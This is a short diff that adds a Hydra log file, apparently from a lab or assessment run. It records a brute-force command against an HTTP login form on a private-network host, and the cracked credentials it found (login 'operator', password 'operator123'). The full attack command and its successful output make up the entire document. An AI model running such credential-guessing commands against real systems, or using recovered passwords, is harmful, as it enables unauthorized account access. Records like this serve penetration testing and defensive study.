@@ -1,0 +1,2 @@
+# Hydra v9.8dev run at 2026-12-03 08:31:40 on 192.168.100.236 http-post-form (hydra -L /tmp/tmp.gzr2iYyJPW -P /tmp/tmp.cMdmxoIrnN -s 8080 -f -o runs/attack/sa-c3-5-20261203T013127Z/hydra-20261203T013133Z.txt 192.168.100.236 http-post-form /login:username=^USER^&password=^PASS^:1=:F=Username atau password salah)
+[8080][http-post-form] host: 192.168.100.236   login: operator   password: operator123
